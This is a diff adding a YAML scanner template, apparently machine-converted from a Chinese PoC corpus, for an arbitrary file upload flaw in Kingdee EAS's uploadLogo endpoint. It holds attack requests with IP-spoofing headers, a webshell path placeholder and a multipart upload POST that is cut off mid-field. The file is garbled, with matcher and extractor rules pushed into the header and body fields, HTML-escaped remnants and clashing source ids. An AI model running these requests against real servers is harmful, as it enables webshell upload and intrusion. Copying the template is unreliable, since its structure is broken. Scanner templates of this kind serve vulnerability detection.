@@ -1,0 +1,144 @@
+Id:
+VulnIde: 'vuln-Tss-4950'
+Name: '金蝶-EAS-任意文件上传-uploadlogo'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/portal/res/file/upload/{{shell}}'
+    Headers: |-
+      X-Originating-IP: 127.0.0.1
+      X-Forwarded-For: 127.0.0.1
+      X-Remote-Addr: 127.0.0.1
+      X-Remote-IP: 127.0.0.1
+      User-Agent: Mozilla/5.0 (iPod; U; CPU iPhone OS 3_0 like Mac OS X; ko-KR) AppleWebKit/535.16.4 (KHTML, like Gecko) Version/3.0.5 Mobile/8B117 Safari/6535.16.4
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - "contains(body_2,'12321') && status_code_2 == 200"
+      extractors:
+      - type: regex
+      name: shell
+      internal: true
+      regex:
+      - "2[0-9]{1,100}.jsp"
+      - type: dsl
+      dsl:
+      - "body_2"
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】金蝶-EAS-任意文件上传-uploadlogo
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: Kingdee-EAS-uploadLogo-upload
+  info:
+   name: 金蝶-EAS-uploadlogo-任意文件上传
+   author: rain
+   severity: high
+  variables:
+   filename: "{{to_lower(rand_base(10))}}"
+   boundary: "{{to_lower(rand_base(20))}}"
+  requests:
+   - raw:
+   - |
+   POST /plt_portal/setting/uploadLogo.action HTTP/1.1
+   Host: {{Hostname}}
+   X-Originating-IP: 127.0.0.1
+   X-Forwarded-For: 127.0.0.1
+   X-Remote-Addr: 127.0.0.1
+   X-Remote-IP: 127.0.0.1
+   User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.5060.53 Safari/537.36
+   Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+   Content-Type: multipart/form-data; boundary=----{{boundary}}
+   ------{{boundary}}
+   Content-Disposition: form-data; name="chooseLanguage_top"
+   ch
+   ------{{boundary}}
+   Content-Disposition: form-data; name="dataCenter"
+   xx
+   ------{{boundary}}
+   Content-Disposition: form-data; name="
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-6327）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106327
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶-EAS-任意文件上传-uploadlogo
+    Description: |
+      【语料描述】金蝶-EAS-任意文件上传-uploadlogo
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: Kingdee-EAS-uploadLogo-upload
+      info:
+       name: 金蝶-EAS-uploadlogo-任意文件上传
+       author: rain
+       severity: high
+      variables:
+       filename: "{{to_lower(rand_base(10))}}"
+       boundary: "{{to_lower(rand_base(20))}}"
+      requests:
+       - raw:
+       - |
+       POST /plt_portal/setting/uploadLogo.action HTTP/1.1
+       Host: {{Hostname}}
+       X-Originating-IP: 127.0.0.1
+       X-Forwarded-For: 127.0.0.1
+       X-Remote-Addr: 127.0.0.1
+       X-Remote-IP: 127.0.0.1
+       User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.5060.53 Safari/537.36
+       Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+       Content-Type: multipart/form-data; boundary=----{{boundary}}
+       ------{{boundary}}
+       Content-Disposition: form-data; name="chooseLanguage_top"
+       ch
+       ------{{boundary}}
+       Content-Disposition: form-data; name="dataCenter"
+       xx
+       ------{{boundary}}
+       Content-Disposition: form-data; name="
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-6327）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-6327)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-6327). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
